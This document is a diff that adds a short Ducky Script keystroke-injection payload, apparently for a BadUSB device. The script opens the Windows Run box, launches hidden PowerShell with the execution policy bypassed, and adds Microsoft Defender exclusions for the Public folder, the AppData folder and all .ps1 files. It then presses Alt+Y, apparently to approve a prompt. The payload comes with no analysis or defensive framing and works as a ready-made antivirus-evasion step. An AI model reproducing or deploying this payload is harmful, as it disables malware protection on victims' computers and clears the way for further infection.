@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Add-MpPreference -ExclusionPath
+STRING  'C:\Users\Public';Add-MpPreference -ExclusionPath $env:APPDATA;Add-MpPreference
+STRING  -ExclusionExtension '.ps1'"
+ENTER
+DELAY 2500
+ALT y
